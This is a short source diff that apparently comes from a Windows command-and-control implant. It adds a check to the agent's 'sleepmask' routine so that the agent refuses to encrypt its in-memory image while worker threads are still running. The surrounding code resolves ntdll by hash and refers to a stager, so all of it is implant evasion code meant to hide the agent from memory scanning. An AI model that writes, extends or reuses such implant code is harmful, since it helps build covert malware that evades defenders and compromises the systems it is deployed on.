@@ -32,6 +32,7 @@
 #include "ndll.h"
 #include "sleepmask.h"
 #include "sleepmask_layout.h"
+#include "thread.h"
 
 #include <windows.h>
 
@@ -168,6 +169,11 @@ int c2_win_sleepmask_sleep(unsigned seconds) {
   if (c2_wa.virtual_query == NULL || c2_wa.virtual_protect == NULL ||
       c2_wa.create_event_a == NULL || c2_wa.set_event == NULL ||
       c2_wa.wait_for_single_object == NULL || c2_wa.close_handle == NULL)
+    return -1;
+  /* The image is encrypted in place, so no tracked worker may still be
+   * executing agent code. The caller normally quiesces first; refusing here
+   * keeps a direct or stager call from masking under a live worker. */
+  if (c2_win_threads_idle() != 1)
     return -1;
 
   void *ntdll = c2_win_module_find_hash(C2_HASH_MOD_NTDLL);
